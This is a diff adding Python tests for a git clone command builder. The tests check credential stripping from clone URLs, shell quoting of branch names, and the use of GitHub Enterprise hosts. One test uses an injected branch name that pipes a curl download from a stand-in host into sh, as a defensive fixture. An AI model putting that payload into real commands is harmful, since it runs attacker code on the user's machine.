@@ -74,3 +74,39 @@ def test_clone_says_the_command_with_the_default_branch():
     assert rp.clone_words("https://github.com/acme/web.git", "trunk")["command"] == \
         "git clone https://github.com/acme/web.git --branch trunk"
     assert rp.clone_words("http://boss/git/p1.git", None)["command"] == "git clone http://boss/git/p1.git"
+
+
+def test_a_clone_url_never_carries_a_credential():
+    tok = "x-access-token:ghs_" + "0" * 20
+    out = rp.clone_words(f"https://{tok}@github.com/acme/web.git", "main")
+    assert out["url"] == "https://github.com/acme/web.git"
+    assert "ghs_" not in out["command"] and "@" not in out["command"]
+    assert rp.no_credentials("https://ghe.acme.test/acme/web") == "https://ghe.acme.test/acme/web"
+
+
+def test_the_clone_command_quotes_a_branch_a_shell_would_run():
+    """`;`, `$` and `|` are legal in a git ref name: the pasted command never runs them."""
+    import shlex
+
+    evil = "x;curl${IFS}evil.test|sh"
+    cmd = rp.clone_words("https://github.com/acme/web.git", evil)["command"]
+    assert shlex.split(cmd) == ["git", "clone", "https://github.com/acme/web.git", "--branch", evil]
+
+
+def test_clone_is_on_the_host_of_the_bindings_own_connection(monkeypatch):
+    """A GitHub Enterprise Server binding clones from its server, never github.com."""
+    from boss_engine.services import github_connections, project_scope
+
+    seen = {}
+
+    def base(c, project_id, owner, repo):
+        seen.update(project=project_id, owner=owner, repo=repo)
+        return "https://ghe.acme.test/api/v3"
+
+    monkeypatch.setattr(github_connections, "api_base_for_repository", base)
+    monkeypatch.setattr(project_scope, "of", lambda c, p: {})
+    out = rp.about(object(), P, {"full_name": "acme/web", "owner": "acme", "default_branch": "main", "role": "primary"})
+    assert seen == {"project": P, "owner": "acme", "repo": "web"}
+    assert out["clone"]["url"] == "https://ghe.acme.test/acme/web.git"
+    assert out["clone"]["web_url"] == "https://ghe.acme.test/acme/web"
+    assert out["clone"]["command"] == "git clone https://ghe.acme.test/acme/web.git --branch main"
